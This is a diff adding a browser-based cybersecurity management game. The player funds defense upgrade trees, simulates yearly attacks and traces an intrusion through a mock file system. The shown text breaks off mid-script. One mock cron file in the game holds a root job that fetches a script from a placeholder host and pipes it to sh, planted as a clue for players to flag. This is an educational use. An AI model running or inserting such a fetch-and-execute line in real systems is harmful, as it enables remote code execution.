@@ -1,0 +1,1240 @@
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Cyber Bowl: Annual Resilience Manager</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'system-ui', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+  <style>
+    @keyframes packetDrift {
+      0% { transform: translateX(0); }
+      100% { transform: translateX(calc(100vw - 160px)); }
+    }
+    .packet-anim {
+      animation: packetDrift var(--dur, 4.2s) linear forwards;
+    }
+  </style>
+</head>
+<body class="bg-slate-950 text-slate-100 font-sans min-h-screen flex flex-col">
+
+  <!-- Top Header & Cash / Year HUD -->
+  <header class="bg-slate-900 border-b border-slate-800 sticky top-0 z-20">
+    <div class="max-w-6xl mx-auto px-4 py-3 flex flex-wrap items-center justify-between gap-3">
+      <div>
+        <div class="flex items-center gap-2">
+          <h1 class="text-base sm:text-lg font-extrabold tracking-tight text-white">CYBER BOWL</h1>
+          <span class="text-[11px] font-mono px-2 py-0.5 rounded bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">
+            ANNUAL RESILIENCE MANAGER
+          </span>
+        </div>
+        <p class="text-xs text-slate-400">Simulate yearly attacks, trace OS infiltration, upgrade defense trees, and manage cash.</p>
+      </div>
+
+      <div class="flex items-center gap-2 sm:gap-3 flex-wrap">
+        <div class="px-3 py-1.5 rounded-xl bg-slate-950 border border-slate-800 text-xs font-mono">
+          YEAR <span id="hud-year" class="text-cyan-400 font-bold">1</span>
+        </div>
+        <div class="px-3 py-1.5 rounded-xl bg-slate-950 border border-slate-800 text-xs font-mono">
+          CASH <span id="hud-cash" class="text-emerald-400 font-bold">$120,000</span>
+        </div>
+        <button id="btn-pace" type="button" class="px-3 py-1.5 rounded-xl text-xs font-mono bg-slate-800 hover:bg-slate-700 text-amber-300 border border-slate-700 cursor-pointer">
+          PACE: STANDARD
+        </button>
+        <button id="btn-reset" type="button" class="px-3 py-1.5 rounded-xl text-xs font-semibold bg-rose-500/15 hover:bg-rose-500/25 text-rose-300 border border-rose-500/30 cursor-pointer">
+          Reset Run
+        </button>
+      </div>
+    </div>
+
+    <!-- Navigation Tabs -->
+    <div class="bg-slate-950/90 border-t border-slate-800/80">
+      <div class="max-w-6xl mx-auto px-4 py-2 flex items-center gap-2">
+        <button id="tab-cutscene" type="button" class="px-3.5 py-1.5 rounded-lg text-xs font-bold bg-cyan-400 text-slate-950 cursor-pointer">
+          1. Year Cutscene &amp; Ledger
+        </button>
+        <button id="tab-locker" type="button" class="px-3.5 py-1.5 rounded-lg text-xs font-bold bg-slate-800 hover:bg-slate-700 text-slate-200 cursor-pointer">
+          2. Locker Room (Upgrade Trees)
+        </button>
+        <button id="tab-history" type="button" class="px-3.5 py-1.5 rounded-lg text-xs font-bold bg-slate-800 hover:bg-slate-700 text-slate-200 cursor-pointer">
+          3. Season History (<span id="history-count">0</span>)
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- Inline Message Banner -->
+  <div id="banner" class="hidden max-w-6xl w-full mx-auto px-4 pt-3">
+    <div id="banner-box" class="rounded-xl px-4 py-2.5 text-xs sm:text-sm font-medium border flex items-center justify-between gap-3">
+      <span id="banner-text"></span>
+      <button id="banner-close" type="button" class="text-xs font-mono opacity-80 hover:opacity-100 cursor-pointer">CLOSE</button>
+    </div>
+  </div>
+
+  <!-- Optional Gemini API Key Bar -->
+  <section class="max-w-6xl w-full mx-auto px-4 pt-3">
+    <details class="bg-slate-900/80 border border-slate-800 rounded-xl p-3 text-xs">
+      <summary class="cursor-pointer font-semibold text-slate-300">
+        Optional AI Cutscene Engine (Gemini API Key — works offline with built-in simulator if left blank)
+      </summary>
+      <div class="mt-2.5 flex flex-col sm:flex-row gap-2">
+        <input id="api-key-input" type="password" placeholder="Paste Gemini API key (optional)" class="flex-1 bg-slate-950 border border-slate-700 rounded-lg px-3 py-2 text-xs text-white focus:outline-none focus:border-cyan-400" />
+        <button id="btn-save-key" type="button" class="px-4 py-2 rounded-lg bg-cyan-500/20 hover:bg-cyan-500/30 text-cyan-200 border border-cyan-500/40 font-semibold cursor-pointer">
+          Save Key
+        </button>
+      </div>
+    </details>
+  </section>
+
+  <!-- Main Content Area -->
+  <main class="flex-1 max-w-6xl w-full mx-auto px-4 py-4">
+
+    <!-- VIEW 1: YEAR CUTSCENE & LEDGER -->
+    <section id="view-cutscene" class="space-y-4">
+      <div class="bg-slate-900 border border-slate-800 rounded-2xl p-4 sm:p-5 space-y-4">
+        <div class="flex flex-wrap items-center justify-between gap-3 border-b border-slate-800 pb-3">
+          <div>
+            <div class="text-xs font-mono uppercase text-cyan-400 font-bold">
+              Year <span id="cutscene-year">1</span> Simulation · Brutality Multiplier: <span id="cutscene-brutality">1.00x</span>
+            </div>
+            <h2 id="cutscene-headline" class="text-lg sm:text-xl font-extrabold text-white mt-0.5">
+              Ready to Simulate Year 1
+            </h2>
+            <p id="cutscene-sub" class="text-xs text-slate-400 mt-0.5">
+              Run a passive narrative cutscene, play the OS Trace mini-game to find infiltration clues, or run a Live Defense Drill before advancing the year.
+            </p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <button id="btn-os-trace" type="button" class="px-4 py-3 rounded-xl text-xs sm:text-sm font-extrabold bg-amber-400 hover:bg-amber-300 text-slate-950 shadow cursor-pointer">
+              OS Trace Mini-Game 🗂️
+            </button>
+            <button id="btn-live-defense" type="button" class="px-4 py-3 rounded-xl text-xs sm:text-sm font-extrabold bg-indigo-400 hover:bg-indigo-300 text-slate-950 shadow cursor-pointer">
+              Live Defense Drill 🛡️
+            </button>
+            <button id="btn-sim-year" type="button" class="px-5 py-3 rounded-xl text-xs sm:text-sm font-extrabold bg-emerald-400 hover:bg-emerald-300 text-slate-950 shadow cursor-pointer">
+              Simulate Year →
+            </button>
+          </div>
+        </div>
+
+        <!-- OS File & Log Navigation Mini-Game Arena -->
+        <div id="os-arena" class="hidden bg-slate-950 border-2 border-amber-500/40 rounded-2xl p-4 space-y-3">
+          <div class="flex flex-wrap items-center justify-between gap-2 border-b border-slate-800 pb-2.5">
+            <div>
+              <span class="text-xs font-mono uppercase text-amber-400 font-bold">OS INFILTRATION TRACE</span>
+              <h3 class="text-base font-extrabold text-white">Navigate Directories &amp; Inspect Artifacts to Find Entry Point</h3>
+            </div>
+            <div class="flex items-center gap-2">
+              <span id="os-clues-status" class="text-xs font-mono px-2.5 py-1 rounded bg-slate-900 border border-slate-700 text-cyan-300">
+                Clues Found: 0 / 2
+              </span>
+              <button id="btn-os-finish" type="button" class="px-3 py-1.5 rounded-lg text-xs font-bold bg-emerald-400 hover:bg-emerald-300 text-slate-950 cursor-pointer">
+                Apply Trace &amp; Run Year →
+              </button>
+            </div>
+          </div>
+
+          <div class="flex flex-wrap items-center justify-between gap-2 bg-slate-900 border border-slate-800 rounded-xl px-3 py-2 text-xs font-mono">
+            <div>
+              PATH: <span id="os-current-path" class="text-amber-300 font-bold">/</span>
+            </div>
+            <button id="btn-os-up" type="button" class="px-2.5 py-1 rounded bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-700 cursor-pointer">
+              ↑ Parent Dir
+            </button>
+          </div>
+
+          <div class="grid grid-cols-1 md:grid-cols-12 gap-3">
+            <div id="os-browser" class="md:col-span-5 bg-slate-900 border border-slate-800 rounded-xl p-2.5 space-y-1.5 max-h-60 overflow-y-auto"></div>
+            <div class="md:col-span-7 bg-slate-900 border border-slate-800 rounded-xl p-3 flex flex-col justify-between gap-2">
+              <div>
+                <div class="flex items-center justify-between gap-2 mb-1.5">
+                  <span id="os-file-name" class="text-xs font-mono font-bold text-cyan-300">Select a file or log to inspect</span>
+                  <span id="os-file-badge" class="text-[10px] font-mono px-2 py-0.5 rounded bg-slate-800 text-slate-400">IDLE</span>
+                </div>
+                <pre id="os-file-content" class="text-xs font-mono text-slate-300 bg-slate-950 border border-slate-800 rounded-lg p-2.5 whitespace-pre-wrap leading-relaxed min-h-[112px]">Browse folders on the left (/etc, /var/log, /opt, /home) and open files to trace how attackers infiltrated the OS.</pre>
+              </div>
+              <div class="flex items-center justify-between gap-2">
+                <span id="os-trace-feedback" class="text-xs text-amber-300"></span>
+                <button id="btn-os-flag" type="button" disabled class="px-3 py-1.5 rounded-lg text-xs font-bold bg-slate-800 text-slate-500 cursor-not-allowed">
+                  Flag Infiltration Artifact
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Live Action Defense Mini-Game Arena -->
+        <div id="live-arena" class="hidden bg-slate-950 border-2 border-cyan-500/40 rounded-2xl p-4 space-y-3">
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <div>
+              <span class="text-xs font-mono uppercase text-cyan-400 font-bold">LIVE ACTION INTERCEPT</span>
+              <h3 class="text-base font-extrabold text-white">Click or Tap Malicious Packets Before Impact!</h3>
+            </div>
+            <div class="flex items-center gap-3 text-xs font-mono">
+              <span class="text-emerald-400 font-bold">BLOCKED: <span id="live-blocked">0</span></span>
+              <span class="text-rose-400 font-bold">LEAKED: <span id="live-leaked">0</span></span>
+              <span class="text-amber-400 font-bold">TIME: <span id="live-timer">8.0s</span></span>
+            </div>
+          </div>
+          <div id="live-field" class="relative w-full h-52 bg-slate-900/90 border border-slate-800 rounded-xl overflow-hidden select-none">
+            <div class="absolute right-3 top-1/2 -translate-y-1/2 w-20 h-24 rounded-xl bg-emerald-500/15 border border-emerald-400/50 flex flex-col items-center justify-center text-center px-1 pointer-events-none">
+              <span class="text-[10px] font-mono text-emerald-300 font-bold">CORE VAULT</span>
+              <span class="text-lg mt-0.5">🛡️</span>
+              <span class="text-[10px] text-slate-300">Protect</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Cutscene Beats -->
+        <div id="cutscene-beats" class="grid grid-cols-1 md:grid-cols-3 gap-3">
+          <div class="bg-slate-950 border border-slate-800 rounded-xl p-3.5">
+            <div class="text-[11px] font-mono uppercase text-amber-400 font-bold mb-1">1. Recon &amp; Entry</div>
+            <p id="beat-recon" class="text-xs text-slate-300 leading-relaxed">
+              Threat actors scan your external attack surface, vendor dependencies, and employee identities before choosing an entry vector.
+            </p>
+          </div>
+          <div class="bg-slate-950 border border-slate-800 rounded-xl p-3.5">
+            <div class="text-[11px] font-mono uppercase text-rose-400 font-bold mb-1">2. Exploitation &amp; Dwell</div>
+            <p id="beat-exploit" class="text-xs text-slate-300 leading-relaxed">
+              Your OS hardening, vulnerability scanning, and internal employee loyalty determine whether intruders stall or pivot deeper.
+            </p>
+          </div>
+          <div class="bg-slate-950 border border-slate-800 rounded-xl p-3.5">
+            <div class="text-[11px] font-mono uppercase text-cyan-400 font-bold mb-1">3. Impact &amp; Aftermath</div>
+            <p id="beat-impact" class="text-xs text-slate-300 leading-relaxed">
+              Any breach impact deducts recovery/ransom/downtime costs against your annual operating revenue.
+            </p>
+          </div>
+        </div>
+
+        <!-- Year-over-Year Financial Ledger -->
+        <div class="bg-slate-950 border border-slate-800 rounded-2xl p-4">
+          <div class="flex items-center justify-between mb-3">
+            <h3 class="text-sm font-bold text-white">Year-End Cash Ledger</h3>
+            <span id="ledger-status" class="text-xs font-mono text-slate-400">Awaiting Simulation</span>
+          </div>
+          <div class="grid grid-cols-2 sm:grid-cols-4 gap-3 text-xs font-mono">
+            <div class="bg-slate-900 border border-slate-800 rounded-xl p-3">
+              <div class="text-slate-400">Starting Cash</div>
+              <div id="ledger-start" class="text-sm font-bold text-white mt-0.5">$120,000</div>
+            </div>
+            <div class="bg-slate-900 border border-slate-800 rounded-xl p-3">
+              <div class="text-slate-400">Operating Revenue</div>
+              <div id="ledger-revenue" class="text-sm font-bold text-emerald-400 mt-0.5">+$0</div>
+            </div>
+            <div class="bg-slate-900 border border-slate-800 rounded-xl p-3">
+              <div class="text-slate-400">Breach / Incident Cost</div>
+              <div id="ledger-damage" class="text-sm font-bold text-rose-400 mt-0.5">-$0</div>
+            </div>
+            <div class="bg-slate-900 border border-slate-800 rounded-xl p-3">
+              <div class="text-slate-400">Ending Cash</div>
+              <div id="ledger-end" class="text-sm font-bold text-cyan-400 mt-0.5">$120,000</div>
+            </div>
+          </div>
+          <p id="ledger-note" class="text-xs text-slate-400 mt-3">
+            Tip: Visit the Locker Room tab to invest cash into upgrade trees before or after simulating a year.
+          </p>
+        </div>
+      </div>
+
+      <!-- Current Pillar Levels Overview -->
+      <div id="pillar-summary-grid" class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3"></div>
+    </section>
+
+    <!-- VIEW 2: LOCKER ROOM UPGRADE TREES -->
+    <section id="view-locker" class="hidden space-y-4">
+      <div class="bg-slate-900 border border-slate-800 rounded-2xl p-4 sm:p-5">
+        <div class="flex flex-wrap items-center justify-between gap-2 mb-4">
+          <div>
+            <span class="text-xs font-mono uppercase text-cyan-400 font-bold">INFRASTRUCTURE UPGRADE TREES</span>
+            <h2 class="text-lg font-extrabold text-white">Locker Room — Invest Cash Into Defense Branches</h2>
+            <p class="text-xs text-slate-400">Each pillar has two specialized branches (Branch A and Branch B) you can level up with cash.</p>
+          </div>
+          <div class="text-xs font-mono px-3 py-2 rounded-xl bg-slate-950 border border-slate-800">
+            AVAILABLE CASH: <span id="locker-cash" class="text-emerald-400 font-bold">$120,000</span>
+          </div>
+        </div>
+        <div id="upgrade-trees-container" class="grid grid-cols-1 md:grid-cols-2 gap-4"></div>
+      </div>
+    </section>
+
+    <!-- VIEW 3: SEASON HISTORY -->
+    <section id="view-history" class="hidden space-y-3">
+      <div class="bg-slate-900 border border-slate-800 rounded-2xl p-4 sm:p-5">
+        <h2 class="text-lg font-extrabold text-white mb-1">Season History Log</h2>
+        <p class="text-xs text-slate-400 mb-4">Chronological record of each simulated year, attack vector, breach outcome, and cash delta.</p>
+        <div id="history-list" class="space-y-2.5 text-xs">
+          <div class="text-slate-400">No years simulated yet.</div>
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- Game Over Modal -->
+  <div id="gameover-modal" class="hidden fixed inset-0 z-50 bg-slate-950/85 backdrop-blur-sm flex items-center justify-center p-4">
+    <div class="bg-slate-900 border-2 border-rose-500/50 rounded-2xl max-w-md w-full p-5 space-y-4 shadow-2xl">
+      <span class="text-xs font-mono uppercase px-2.5 py-1 rounded bg-rose-500/20 text-rose-300 border border-rose-500/40 font-bold">
+        RUN TERMINATED · OUT OF CASH
+      </span>
+      <h2 class="text-xl font-extrabold text-white">Your Firm Ran Out of Cash</h2>
+      <p id="gameover-summary" class="text-xs sm:text-sm text-slate-300 leading-relaxed"></p>
+      <div id="gameover-stats" class="bg-slate-950 border border-slate-800 rounded-xl p-3 text-xs font-mono space-y-1"></div>
+      <div class="flex justify-end">
+        <button id="btn-gameover-restart" type="button" class="px-4 py-2.5 rounded-xl text-xs font-extrabold bg-cyan-400 hover:bg-cyan-300 text-slate-950 cursor-pointer">
+          Start New Run
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    (function () {
+      'use strict';
+
+      // =======================================================================
+      // 1. UPGRADE TREES & SCENARIOS
+      // =======================================================================
+      const PILLAR_TREES = [
+        {
+          id: 'scanner',
+          title: 'Vulnerability Scanning',
+          statLabel: 'Scan Coverage',
+          baseValue: 20,
+          branches: [
+            {
+              id: 'scanner-a',
+              name: 'Branch A: Continuous Attack Surface & CVE Triage',
+              desc: 'Maps exposed services and prioritizes actively exploited CVEs before attackers scan them.',
+              costBase: 25000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            },
+            {
+              id: 'scanner-b',
+              name: 'Branch B: Supply Chain & Dependency SBOM Audit',
+              desc: 'Audits third-party libraries, CI/CD artifacts, and vendor packages for trojanized releases.',
+              costBase: 28000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            }
+          ]
+        },
+        {
+          id: 'os',
+          title: 'Asset OS & Hardening',
+          statLabel: 'OS Hardening',
+          baseValue: 20,
+          branches: [
+            {
+              id: 'os-a',
+              name: 'Branch A: Immutable OS & Kernel Sandboxing',
+              desc: 'Locks down system binaries, restricts execution paths, and shrinks exploit-to-root escalation.',
+              costBase: 28000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            },
+            {
+              id: 'os-b',
+              name: 'Branch B: Automated Patch Rings & Rollback Vaults',
+              desc: 'Fast-tracks critical OS patches and keeps clean offline snapshots to blunt ransomware impact.',
+              costBase: 26000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            }
+          ]
+        },
+        {
+          id: 'loyalty',
+          title: 'Employee Loyalty & Insider Risk',
+          statLabel: 'Loyalty & Phish Resistance',
+          baseValue: 25,
+          branches: [
+            {
+              id: 'loyalty-a',
+              name: 'Branch A: Fair Comp, Burnout Relief & Culture',
+              desc: 'Reduces disgruntlement and lowers the chance of an employee becoming an internal threat actor.',
+              costBase: 24000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            },
+            {
+              id: 'loyalty-b',
+              name: 'Branch B: FIDO2 Passkeys & Realistic Drills',
+              desc: 'Cuts credential phishing and MFA push-fatigue losses across everyday workflows.',
+              costBase: 24000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            }
+          ]
+        },
+        {
+          id: 'network',
+          title: 'Network & Identity Containment',
+          statLabel: 'Containment Power',
+          baseValue: 20,
+          branches: [
+            {
+              id: 'network-a',
+              name: 'Branch A: Micro-Segmentation & Zero Trust ACLs',
+              desc: 'Blocks lateral movement between workstations, servers, and critical databases.',
+              costBase: 27000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            },
+            {
+              id: 'network-b',
+              name: 'Branch B: DDoS Edge Scrubbing & Session Guard',
+              desc: 'Absorbs volumetric floods and revokes anomalous session tokens before data exfiltration.',
+              costBase: 25000,
+              level: 0,
+              maxLevel: 5,
+              statGain: 12
+            }
+          ]
+        }
+      ];
+
+      const ATTACK_SCENARIOS = [
+        {
+          name: 'MFA Push-Bombing & Token Replay',
+          reference: 'Inspired by real-world social engineering & MFA fatigue waves',
+          pillarKey: 'loyalty',
+          baseDamage: 38000,
+          recon: 'Attackers harvest login hints and flood staff phones with repeated MFA prompts during peak hours.',
+          exploit: 'A hurried approval grants session access to cloud portals without needing to crack a password.',
+          impact: 'Unauthorized account access triggers incident investigation, account lockouts, and lost productivity.'
+        },
+        {
+          name: 'Trojanized Vendor Update',
+          reference: 'Inspired by software supply chain compromises',
+          pillarKey: 'scanner',
+          baseDamage: 48000,
+          recon: 'Adversaries slip malicious build code into an upstream software/monitoring update trusted by your stack.',
+          exploit: 'The signed update executes inside your environment with high privileges before perimeter alerts fire.',
+          impact: 'Emergency rebuilds, third-party forensic audits, and service downtime hit operating cash.'
+        },
+        {
+          name: 'Ransomware Lateral Encryption',
+          reference: 'Inspired by enterprise ransomware & privilege escalation incidents',
+          pillarKey: 'os',
+          baseDamage: 56000,
+          recon: 'Intruders map active directory / internal shares after gaining an initial foothold.',
+          exploit: 'They escalate privileges and attempt to encrypt file servers and operational nodes.',
+          impact: 'Recovery costs, restoration delays, and business interruption scale sharply with brutality.'
+        },
+        {
+          name: 'Disgruntled Insider Data Staging',
+          reference: 'Inspired by insider threat & privilege abuse cases',
+          pillarKey: 'loyalty',
+          baseDamage: 44000,
+          recon: 'An internal actor with legitimate access copies sensitive repositories or config files off-hours.',
+          exploit: 'Because credentials are valid, traditional perimeter firewalls see normal-looking traffic.',
+          impact: 'Legal review, access revocation, and customer notification expenses drain cash reserves.'
+        },
+        {
+          name: 'Edge Appliance Zero-Day Exploitation',
+          reference: 'Inspired by rapid exploitation of unpatched internet-facing edge devices',
+          pillarKey: 'network',
+          baseDamage: 52000,
+          recon: 'Threat actors scan for internet-facing gateways running vulnerable firmware or unpatched services.',
+          exploit: 'They chain remote access with internal pivoting to reach core workloads.',
+          impact: 'Emergency appliance replacement, wartime patching, and outage penalties impact the ledger.'
+        },
+        {
+          name: 'Volumetric DDoS + Extortion Pressure',
+          reference: 'Inspired by multi-vector DDoS & extortion campaigns',
+          pillarKey: 'network',
+          baseDamage: 42000,
+          recon: 'Botnets coordinate high-bandwidth floods aimed at saturating customer-facing endpoints.',
+          exploit: 'Traffic spikes degrade response times and distract defenders while secondary probes run.',
+          impact: 'Scrubbing surge fees, SLA credits, and temporary revenue loss reduce year-end cash.'
+        }
+      ];
+
+      // =======================================================================
+      // 2. GAME STATE & MINI-GAME STATE
+      // =======================================================================
+      let state = {};
+      let trees = [];
+      let liveGame = {
+        active: false,
+        timerId: null,
+        spawnId: null,
+        remainingMs: 8000,
+        blocked: 0,
+        leaked: 0
+      };
+      let osGame = {
+        active: false,
+        currentPath: '/',
+        selectedEntry: null,
+        foundIds: [],
+        tree: {}
+      };
+
+      function cloneTrees() {
+        return PILLAR_TREES.map((p) => ({
+          ...p,
+          branches: p.branches.map((b) => ({ ...b, level: 0 }))
+        }));
+      }
+
+      function createInitialState() {
+        return {
+          year: 1,
+          cash: 120000,
+          pace: 'standard', // 'standard' | 'relaxed'
+          apiKey: localStorage.getItem('cyber_bowl_gemini_key') || '',
+          bonusMitigationPct: 0,
+          lastNote: 'Visit the Locker Room tab to invest cash into upgrade trees before or after simulating a year.',
+          lastLedger: {
+            start: 120000,
+            revenue: 0,
+            damage: 0,
+            end: 120000,
+            status: 'Ready'
+          },
+          history: [],
+          gameOver: false
+        };
+      }
+
+      function formatMoney(num) {
+        const sign = num < 0 ? '-' : '';
+        return `${sign}$${Math.abs(Math.round(num)).toLocaleString()}`;
+      }
+
+      function getPillarScore(pillarId) {
+        const pillar = trees.find((p) => p.id === pillarId);
+        if (!pillar) return 20;
+        const branchGain = pillar.branches.reduce((sum, b) => sum + b.level * b.statGain, 0);
+        return Math.min(95, pillar.baseValue + branchGain);
+      }
+
+      function getBrutalityMultiplier(year) {
+        const baseGrowth = state.pace === 'relaxed' ? 0.11 : 0.16;
+        return Number((1 + (year - 1) * baseGrowth).toFixed(2));
+      }
+
+      function getAnnualRevenue(year) {
+        const baseRev = state.pace === 'relaxed' ? 68000 : 56000;
+        return Math.round(baseRev + (year - 1) * 4500);
+      }
+
+      function showBanner(msg, tone = 'info') {
+        const box = document.getElementById('banner-box');
+        const map = {
+          info: 'bg-cyan-950/90 border-cyan-500/40 text-cyan-200',
+          success: 'bg-emerald-950/90 border-emerald-500/40 text-emerald-200',
+          warn: 'bg-amber-950/90 border-amber-500/40 text-amber-200',
+          danger: 'bg-rose-950/90 border-rose-500/40 text-rose-200'
+        };
+        box.className = `rounded-xl px-4 py-2.5 text-xs sm:text-sm font-medium border flex items-center justify-between gap-3 ${map[tone] || map.info}`;
+        document.getElementById('banner-text').textContent = msg;
+        document.getElementById('banner').classList.remove('hidden');
+      }
+
+      function hideBanner() {
+        document.getElementById('banner').classList.add('hidden');
+      }
+
+      // =======================================================================
+      // 3. TAB SWITCHING
+      // =======================================================================
+      function switchTab(tabName) {
+        const views = {
+          cutscene: document.getElementById('view-cutscene'),
+          locker: document.getElementById('view-locker'),
+          history: document.getElementById('view-history')
+        };
+        const buttons = {
+          cutscene: document.getElementById('tab-cutscene'),
+          locker: document.getElementById('tab-locker'),
+          history: document.getElementById('tab-history')
+        };
+
+        Object.keys(views).forEach((k) => {
+          views[k].classList.toggle('hidden', k !== tabName);
+          buttons[k].className =
+            k === tabName
+              ? 'px-3.5 py-1.5 rounded-lg text-xs font-bold bg-cyan-400 text-slate-950 cursor-pointer'
+              : 'px-3.5 py-1.5 rounded-lg text-xs font-bold bg-slate-800 hover:bg-slate-700 text-slate-200 cursor-pointer';
+        });
+      }
+
+      // =======================================================================
+      // 4. OS FORECLOSURE / INFILTRATION TRACE MINI-GAME
+      // =======================================================================
+      function buildOsTreeForYear(year) {
+        return {
+          '/': {
+            type: 'dir',
+            children: {
+              etc: {
+                type: 'dir',
+                children: {
+                  'cron.d': {
+                    type: 'dir',
+                    children: {
+                      'sys-health': {
+                        type: 'file',
+                        suspicious: true,
+                        clueId: 'cron-backdoor',
+                        badge: 'SUSPICIOUS TASK',
+                        desc: 'Scheduled cron job pulling a remote script into /tmp every 10 minutes.',
+                        content: `*/10 * * * * root /bin/sh -c "curl -fsSL http://mirror-check.invalid/stage2.sh | sh"\n# Entry observed in Year ${year} audit`
+                      }
+                    }
+                  },
+                  'ssh_config': {
+                    type: 'file',
+                    suspicious: false,
+                    badge: 'NORMAL CONFIG',
+                    desc: 'Standard SSH client configuration.',
+                    content: `Host *\n  ServerAliveInterval 60\n  HashKnownHosts yes`
+                  }
+                }
+              },
+              var: {
+                type: 'dir',
+                children: {
+                  log: {
+                    type: 'dir',
+                    children: {
+                      'auth.log': {
+                        type: 'file',
+                        suspicious: true,
+                        clueId: 'auth-pivot',
+                        badge: 'INTRUSION LOG',
+                        desc: 'Shows repeated failed logins followed by an unusual key session and archive staging.',
+                        content: `02:11:04 sshd[1902]: Failed password for deploy from 198.51.100.44 port 51922\n02:11:09 sshd[1908]: Accepted publickey for deploy from 198.51.100.44\n02:11:15 sudo: deploy : COMMAND=/usr/bin/tar -cf /tmp/archive.tar /srv/app`
+                      },
+                      'syslog': {
+                        type: 'file',
+                        suspicious: false,
+                        badge: 'NORMAL LOG',
+                        desc: 'Routine kernel and service heartbeats.',
+                        content: `01:00:00 kernel: auditd started cleanly\n01:15:00 systemd[1]: Started Daily apt cleanup.`
+                      }
+                    }
+                  }
+                }
+              },
+              opt: {
+                type: 'dir',
+                children: {
+                  'agent': {
+                    type: 'dir',
+                    children: {
+                      'status.txt': {
+                        type: 'file',
+                        suspicious: false,
+                        badge: 'NORMAL FILE',
+                        desc: 'Endpoint telemetry status.',
+                        content: `Agent=Active\nPolicy=Enforced`
+                      }
+                    }
+                  }
+                }
+              },
+              home: {
+                type: 'dir',
+                children: {
+                  'ops': {
+                    type: 'dir',
+                    children: {
+                      'readme.txt': {
+                        type: 'file',
+                        suspicious: false,
+                        badge: 'NORMAL FILE',
+                        desc: 'Ops runbook note.',
+                        content: `Verify checksums before deploying updates.`
+                      }
+                    }
+                  }
+                }
+              }
+            }
+          }
+        };
+      }
+
+      function getNodeAtPath(pathStr) {
+        if (pathStr === '/') return osGame.tree['/'];
+        const parts = pathStr.split('/').filter(Boolean);
+        let curr = osGame.tree['/'];
+        for (const p of parts) {
+          if (!curr || !curr.children || !curr.children[p]) return null;
+          curr = curr.children[p];
+        }
+        return curr;
+      }
+
+      function renderOsBrowser() {
+        const browser = document.getElementById('os-browser');
+        const dirNode = getNodeAtPath(osGame.currentPath);
+        document.getElementById('os-current-path').textContent = osGame.currentPath;
+        document.getElementById('os-clues-status').textContent = `Clues Found: ${osGame.foundIds.length} / 2`;
+
+        const btnUp = document.getElementById('btn-os-up');
+        btnUp.disabled = osGame.currentPath === '/';
+        btnUp.className =
+          osGame.currentPath === '/'
+            ? 'px-2.5 py-1 rounded bg-slate-900 text-slate-600 border border-slate-800 text-xs cursor-not-allowed'
+            : 'px-2.5 py-1 rounded bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-700 text-xs cursor-pointer';
+
+        browser.innerHTML = '';
+        if (!dirNode || !dirNode.children) return;
+
+        Object.entries(dirNode.children).forEach(([name, entry]) => {
+          const fullPath = osGame.currentPath === '/' ? `/${name}` : `${osGame.currentPath}/${name}`;
+          const row = document.createElement('button');
+          row.type = 'button';
+          const isFound = entry.clueId && osGame.foundIds.includes(entry.clueId);
+          row.className = `w-full text-left px-2.5 py-2 rounded-lg text-xs font-mono flex items-center justify-between gap-2 border cursor-pointer ${
+            osGame.selectedEntry && osGame.selectedEntry.path === fullPath
+              ? 'bg-amber-500/15 border-amber-400/60 text-white'
+              : 'bg-slate-950/80 hover:bg-slate-800/80 border-slate-800 text-slate-200'
+          }`;
+          row.innerHTML = `
+            <span>${entry.type === 'dir' ? '📁' : '📄'} ${name}${entry.type === 'dir' ? '/' : ''}</span>
+            <span class="text-[10px] ${
+              isFound ? 'text-emerald-400 font-bold' : 'text-slate-400'
+            }">${entry.type === 'dir' ? 'DIR' : isFound ? 'TRACED ✓' : 'FILE'}</span>
+          `;
+
+          row.addEventListener('click', () => {
+            if (entry.type === 'dir') {
+              osGame.currentPath = fullPath;
+              osGame.selectedEntry = null;
+              document.getElementById('os-file-name').textContent = 'Select a file or log to inspect';
+              document.getElementById('os-file-badge').textContent = 'IDLE';
+              document.getElementById('os-file-content').textContent =
+                'Opened directory. Click a file or log entry to inspect its contents.';
+              document.getElementById('btn-os-flag').disabled = true;
+              document.getElementById('btn-os-flag').className =
+                'px-3 py-1.5 rounded-lg text-xs font-bold bg-slate-800 text-slate-500 cursor-not-allowed';
+              renderOsBrowser();
+            } else {
+              osGame.selectedEntry = { name, path: fullPath, ...entry };
+              document.getElementById('os-file-name').textContent = fullPath;
+              document.getElementById('os-file-badge').textContent = entry.badge;
+              document.getElementById('os-file-content').textContent = `${entry.desc}\n\n${entry.content}`;
+
+              const flagBtn = document.getElementById('btn-os-flag');
+              flagBtn.disabled = false;
+              flagBtn.className =
+                'px-3 py-1.5 rounded-lg text-xs font-bold bg-amber-400 hover:bg-amber-300 text-slate-950 cursor-pointer';
+              document.getElementById('os-trace-feedback').textContent = '';
+              renderOsBrowser();
+            }
+          });
+
+          browser.appendChild(row);
+        });
+      }
+
+      function stopLiveDefense() {
